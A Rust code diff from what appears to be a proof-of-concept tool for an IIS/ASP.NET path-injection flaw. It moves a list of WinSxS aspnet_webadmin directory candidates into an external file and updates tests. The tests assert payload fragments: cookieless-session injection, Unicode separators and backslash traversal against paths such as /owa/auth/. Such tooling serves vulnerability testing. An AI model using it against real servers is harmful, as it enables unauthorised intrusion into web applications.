@@ -31,48 +31,17 @@ static MARKER: LazyLock<Regex> =
 
 /// `aspnet_webadmin/default.aspx` 的 WinSxS 目录名候选表。
 ///
-/// 尾部哈希无法离线推导，只能枚举。顺序：amd64 优先 → 现役 Server 优先 →
-/// 离线包 → Win7/Win8/2012 → netfx(2.0/3.5) 排最后。
-pub(crate) const WIN_SXS_DIRS: [&str; 35] = [
-    // amd64（64 位应用池）
-    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c",
-    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2",
-    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f",
-    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_a9a412720117039d",
-    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_9e7d724a3f25ca75",
-    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15552.17062_none_145a37d52c8d6cc5",
-    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_a7bb9f8a03f27cbe",
-    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_9c8db9a4a9f36602",
-    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_daf8cb919299ee7a",
-    // x86（32 位应用池 / WOW64）
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_ef68d661186ea5c4",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_e43af07bbe6f8f08",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15552.17062_none_5c076eac410995cb",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14928.17072_none_54c0ce049c17eb90",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14320.17035_none_b49003d23d027f4f",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.10608.17020_none_6659cc18553657c6",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_22a60268a7161780",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9680.16462_none_2197a952a8096c9d",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9664.16426_none_1d363a66af05244f",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9648.17035_none_18da414ab5fbd672",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9632.17020_none_17cb7076b6ef78c3",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9296.16561_none_01eacd562be8b2fc",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9280.16462_none_00dc74402cdc0819",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9264.16426_none_fc7b055433d7bfcb",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9248.17035_none_f81f0c383ace71ee",
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9232.17020_none_f7103b643bc2143f",
-    // netfx- 前缀（.NET 2.0/3.5 组件，多为未压缩 C# 页，命中率低）
-    "x86_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.19041.1_none_a0c3511bd585129a",
-    "amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.19041.1_none_59161a44c108e994",
-    "x86_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.14393.0_none_96dbb48be4b4810e",
-    "amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.14393.0_none_4f2e7db4d0385808",
-    "x86_netfx-aspnet_webadmin_b03f5f7f11d50a3a_6.3.9600.16384_none_fae7ec4908907629",
-];
+/// 与仓库根目录的 `nemes-winsxs.txt` 同步（该文件同时供 `init` 写入配置）。
+/// 尾部哈希无法离线推导，只能枚举；文件内已按 amd64 优先、现役 Server 优先排序。
+pub(crate) static WIN_SXS_DIRS: LazyLock<Vec<String>> = LazyLock::new(|| {
+    let mut seen = std::collections::HashSet::new();
+    include_str!("../../nemes-winsxs.txt")
+        .lines()
+        .map(|line| line.split('#').next().unwrap_or_default().trim())
+        .filter(|name| !name.is_empty() && seen.insert((*name).to_owned()))
+        .map(str::to_owned)
+        .collect()
+});
 
 #[derive(Debug, Clone, Serialize)]
 pub(crate) struct PoCRequest {
@@ -407,7 +376,7 @@ pub(crate) async fn run_poc(
     let path_plans = plans(&page);
     let (app_path, _) = split_app_file(&page);
     let dirs: Vec<String> = if options.winsxs.is_empty() {
-        WIN_SXS_DIRS.iter().map(|d| (*d).to_owned()).collect()
+        WIN_SXS_DIRS.clone()
     } else {
         options.winsxs.clone()
     };
@@ -572,7 +541,7 @@ pub fn template_dump(host: &str, page: &str, dots: usize, winsxs: &[String]) -> 
     let (app_path, _) = split_app_file(&page);
     let dots = if dots == 0 { DEFAULT_DOTS } else { dots };
     let dirs: Vec<String> = if winsxs.is_empty() {
-        WIN_SXS_DIRS.iter().map(|d| (*d).to_owned()).collect()
+        WIN_SXS_DIRS.clone()
     } else {
         winsxs.to_vec()
     };
@@ -610,7 +579,7 @@ pub fn template_summary(
     let first = winsxs
         .first()
         .cloned()
-        .unwrap_or_else(|| WIN_SXS_DIRS[0].to_owned());
+        .unwrap_or_else(|| WIN_SXS_DIRS[0].clone());
     let line = executable_injection(&app_path, &"0".repeat(NONCE_HEX_LEN), &first, dots);
     serde_json::json!({
         "page": page,
@@ -771,7 +740,7 @@ mod tests {
 
     #[test]
     fn injection_path_carries_expected_shape_and_no_bare_backslash_in_url() {
-        let path = injection_preview("/owa/auth/", WIN_SXS_DIRS[0], 8);
+        let path = injection_preview("/owa/auth/", &WIN_SXS_DIRS[0], 8);
         assert!(path.starts_with("/owa/auth/(X(A))/:%E2%80%9D,1)"));
         assert!(path.contains("%23If%20P=0"));
         assert!(path.contains("%E2%80%A8"));
@@ -783,7 +752,7 @@ mod tests {
         let (url_part, rest) = path.split_once('?').unwrap();
         assert!(!url_part.contains('\\'));
         assert_eq!(rest.matches("\\..").count(), 1 + 8 + 4 + 1);
-        assert_eq!(short_winsxs(WIN_SXS_DIRS[0]), "amd64 4.0.14305.0");
+        assert_eq!(short_winsxs(&WIN_SXS_DIRS[0]), "amd64 4.0.14305.0");
     }
 
     #[test]
@@ -815,21 +784,35 @@ mod tests {
             .trim_start_matches("GET ");
         // 占位 canary 与真实 canary 等长，且与实际注入使用同一个应用前缀，长度必须一致。
         let (app_path, _) = split_app_file("/Default.aspx");
-        let real = executable_injection(&app_path, &"a".repeat(NONCE_HEX_LEN), WIN_SXS_DIRS[0], 8);
+        let real = executable_injection(&app_path, &"a".repeat(NONCE_HEX_LEN), &WIN_SXS_DIRS[0], 8);
         assert_eq!(line.len(), real.len());
         let summary = template_summary("TARGET-HOST", "/Default.aspx", 8, &[]);
-        assert_eq!(summary["winsxs_total"], 35);
+        assert_eq!(summary["winsxs_total"], 51);
         assert_eq!(summary["request_line_len"], real.len());
     }
 
     #[test]
     fn every_winsxs_candidate_is_plausible() {
-        assert_eq!(WIN_SXS_DIRS.len(), 35);
-        for dir in WIN_SXS_DIRS {
+        assert_eq!(WIN_SXS_DIRS.len(), 51);
+        for dir in WIN_SXS_DIRS.iter() {
             assert!(dir.contains("-aspnet_webadmin_"));
             assert!(dir.contains("_none_"));
             assert!(
                 crate::nemes_iis::parse_version(dir.rsplit('_').next().unwrap_or("")).is_none()
+            );
+        }
+    }
+
+    #[test]
+    fn default_candidates_cover_modern_legacy_and_arm64() {
+        for expected in [
+            "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.10608.17020_none_1eac954140ba2ec0",
+            "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.551_none_e43af837be6f8353",
+            "arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_9e7d71a83f25cbb9",
+        ] {
+            assert!(
+                WIN_SXS_DIRS.iter().any(|dir| dir == expected),
+                "缺少默认候选 {expected}"
             );
         }
     }
